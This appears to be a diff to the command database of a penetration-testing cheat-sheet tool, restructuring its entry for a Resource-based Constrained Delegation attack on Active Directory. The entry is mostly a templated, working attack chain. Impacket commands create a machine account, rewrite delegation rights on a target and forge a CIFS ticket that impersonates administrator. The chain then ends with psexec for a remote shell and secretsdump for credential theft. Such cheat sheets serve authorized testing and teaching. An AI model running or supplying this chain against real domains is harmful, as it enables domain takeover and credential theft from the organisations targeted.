@@ -7,31 +7,40 @@ usefullCommandList["ad_techniques"] = [
                 "explanation": "Use 'impacket' to perform Resource-based Constrained Delegation (RBCD) attack in Active Directory.",
                 "language": synt_bash,
                 "command": "rbcd # resource-based constrained delegation attack",
-                "command_variation": `##### REQUIREMENTS:
-- "Generic all" permission on the target object (e.g. computer account)
+                "command_variation": ``,
+                "command_list": [
+                    {
+                        "description": "RBCD ",
+                        "command": `##### REQUIREMENTS
+# - (machine) account with an SPN you control
+# - Control over a account that has delegation rights to the target
 
 ##### REFERENCE:
 https://www.hackingarticles.in/genericall-active-directory-abuse/
 
-##### START exploitation
-
-# step 1: Abuse 'MachineAccountQuota' to create a computer account
+# 1. Abuse 'MachineAccountQuota' to create a computer account OR use an existing account you control
 addcomputer.py -method SAMR -dc-ip {{RHOST}} -computer-pass MachinePassTest321 -computer-name machineAccountTest {{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:'{{PASSWORD}}'
 
-# step 2: Rewrite DC's 'AllowedToActOnBehalfOfOtherIdentity' properties
-rbcd.py {{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:'{{PASSWORD}}' -action write -delegate-to '{{HOSTNAME}}$' -delegate-from 'machineAccountTest$' -dc-ip {{RHOST}}
+# 2a. OPTIONAL: check delegation rights
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --find-delegation
 
-# step 3: generate a service ticket for CIFS
-getST.py {{DOMAIN}}.{{ROOTDNS}}/'machineAccountTest$':MachinePassTest321 -spn cifs/{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -impersonate administrator -dc-ip {{RHOST}}
+# 2b Rewrite DC's 'AllowedToActOnBehalfOfOtherIdentity' properties - grants delegation rights.
+# delegate-to = target machine to gain access to
+# delegate-from = account allowed to impersonate users (needs SPN)
+rbcd.py {{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:'{{PASSWORD}}' -action write -delegate-to '<TARGET_OBJECT>' -delegate-from 'machineAccountTest$' -dc-ip {{RHOST}}
 
-# step 4: export the .ccache file for kerberos authentication
+# 3. Generate a service ticket for CIFS
+getST.py {{DOMAIN}}.{{ROOTDNS}}/'machineAccountTest$':MachinePassTest321 -spn cifs/{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -impersonate '<TARGET_OBJECT>' -dc-ip {{RHOST}}
+
+# 4. Export the .ccache file for kerberos authentication
 export KRB5CCNAME=$(pwd)/administrator@cifs_{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
 
-# step 5: exploit as the administrator user
+# 5. Exploit as the administrator user
 psexec.py {{DOMAIN}}.{{ROOTDNS}}/administrator@{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -k -no-pass -dc-ip {{RHOST}}
 secretsdump.py {{DOMAIN}}.{{ROOTDNS}}/administrator@{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -k -no-pass -dc-ip {{RHOST}}
-
-##### END exploitation`
+`
+                    },
+                ]
             },
             {
                 "title": "owns permissions",
